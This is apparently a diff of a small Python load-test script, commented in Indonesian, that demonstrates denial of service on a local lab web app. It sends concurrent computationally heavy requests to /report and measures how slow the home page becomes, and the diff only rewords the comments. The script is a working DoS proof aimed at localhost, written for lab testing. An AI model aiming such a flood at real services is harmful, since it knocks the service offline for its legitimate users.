@@ -1,13 +1,15 @@
 """
-Load test sederhana untuk membuktikan DoS pada target Lab Report System.
-Jalankan: pip install requests
-          python load_test.py
+load test sederhana untuk menguji DoS pada target Lab Report System.
 
-Script ini:
-1. Mengukur baseline response time halaman home (sebelum serangan)
-2. Mengirim beberapa request berat ke /report secara BERSAMAAN (concurrent)
-3. Mengukur response time halaman home LAGI, di tengah-tengah serangan berlangsung
-4. Membandingkan hasilnya sebagai bukti DoS
+cara menjalankan:
+pip install requests
+python load_test.py
+
+tahapan pengujian:
+1. mengukur response time halaman home sebelum serangan
+2. mengirim beberapa request berat ke /report secara bersamaan
+3. mengukur response time halaman home saat serangan berlangsung
+4. membandingkan response time sebelum dan selama serangan
 """
 
 import time
@@ -18,7 +20,7 @@ BASE_URL = "http://127.0.0.1:5000"
 
 
 def ukur_home():
-    """Ukur waktu respons halaman home."""
+    """mengukur waktu respons halaman home."""
     start = time.time()
     try:
         r = requests.get(f"{BASE_URL}/", timeout=30)
@@ -29,7 +31,7 @@ def ukur_home():
 
 
 def serangan(n):
-    """Kirim satu request berat ke /report."""
+    """mengirim satu request dengan beban komputasi tinggi ke halaman /report."""
     start = time.time()
     try:
         requests.get(f"{BASE_URL}/report", params={"n": n}, timeout=60)
@@ -39,8 +41,8 @@ def serangan(n):
 
 
 def main():
-    N_ATTACK = 20_000_000     # besar angka serangan
-    JUMLAH_ATTACKER = 6       # jumlah request serangan bersamaan (simulasi banyak user)
+    N_ATTACK = 20_000_000     # jumlah angka yang diproses oleh server
+    JUMLAH_ATTACKER = 6       # jumlah request yang dikirim secara bersamaan
 
     print("=" * 50)
     print("1. BASELINE — response time home page (normal)")
@@ -55,12 +57,12 @@ def main():
     print("=" * 50)
 
     with concurrent.futures.ThreadPoolExecutor(max_workers=JUMLAH_ATTACKER + 1) as executor:
-        # Lempar semua request serangan secara bersamaan
+        # menjalankan semua request serangan secara bersamaan
         attack_futures = [
             executor.submit(serangan, N_ATTACK) for _ in range(JUMLAH_ATTACKER)
         ]
 
-        # Beri jeda sangat singkat
+        # memberi jeda singkat agar request serangan mulai diproses
         time.sleep(0.5)
 
         print("\n3. MENGUKUR response time home page DI TENGAH SERANGAN:")
@@ -68,7 +70,7 @@ def main():
             elapsed, status = ukur_home()
             print(f"  Request korban {i+1}: {elapsed:.3f} detik (status {status})")
 
-        # Tunggu semua serangan selesai
+        # menunggu sampai semua request serangan selesai diproses
         hasil_attack = [f.result() for f in attack_futures]
 
     print()
